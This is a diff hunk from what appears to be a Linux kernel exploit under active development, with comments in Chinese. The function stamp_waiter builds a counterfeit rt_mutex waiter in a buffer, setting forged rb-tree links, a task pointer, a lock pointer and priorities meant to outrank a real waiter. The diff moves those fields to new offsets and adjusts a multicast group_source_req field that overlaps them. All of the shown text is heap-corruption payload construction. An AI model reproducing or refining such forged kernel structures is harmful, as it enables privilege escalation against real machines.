@@ -2425,21 +2425,21 @@ static void stamp_waiter(void)
         *(uint32_t *)(buf + 0x70) = 200;        /* X.prio > waiter(110) */
         *(uint64_t *)(buf + 0x78) = 0;          /* X.deadline */
         /* ★A430: waiter 后移到 buf+0x90，family@0x88 落在 waiter-0x08，不再覆盖 rb_right */
-        *(uint64_t *)(buf + 0x90) = _pc4;       /* waiter.tree.pc */
-        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.tree.rb_right = 0 ⇒ 写 0 */
-        *(uint64_t *)(buf + 0xa0) = 0;          /* waiter.tree.rb_left = 0 */
-        *(uint64_t *)(buf + 0xa8) = 0;          /* waiter.pi_tree.pc */
+        *(uint64_t *)(buf + 0x80) = _pc4;       /* waiter.tree.pc */
+        *(uint64_t *)(buf + 0x88) = 0;          /* waiter.tree.rb_right = 0 ⇒ 写 0 */
+        *(uint64_t *)(buf + 0x90) = 0;          /* waiter.tree.rb_left = 0 */
+        *(uint64_t *)(buf + 0x98) = 0;          /* waiter.pi_tree.pc */
         *(uint64_t *)(buf + 0xb0) = 0;
         *(uint64_t *)(buf + 0xb8) = 0;
-        *(uint64_t *)(buf + 0xc0) = (uint64_t)g_task;   /* waiter.task */
-        *(uint64_t *)(buf + 0xc8) = _lk;        /* waiter.lock */
-        *(uint32_t *)(buf + 0xd0) = 110;        /* waiter.prio */
-        *(uint64_t *)(buf + 0xd8) = 0;          /* deadline */
+        *(uint64_t *)(buf + 0xb0) = (uint64_t)g_task;   /* waiter.task */
+        *(uint64_t *)(buf + 0xb8) = _lk;        /* waiter.lock */
+        *(uint32_t *)(buf + 0xc0) = 110;        /* waiter.prio */
+        *(uint64_t *)(buf + 0xc8) = 0;          /* deadline */
     }
 
     if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
                                  * ⇒ 用于判别 "-99/合法" 两种情况下拷贝是否落地；src 值由 G12_SRC32 指定 */
-        *(uint16_t *)(buf + 0x88) = AF_INET;
+        *(uint16_t *)(buf + 0x88) = 0;   /* ★A436: 0x88=gf_fmode(MCAST_INCLUDE)，不能写 family */
         *(uint32_t *)(buf + 0x8c) = getenv("G12_SRC32")
             ? (uint32_t)strtoul(getenv("G12_SRC32"), NULL, 0) : 0xdeadbeefUL;
     }
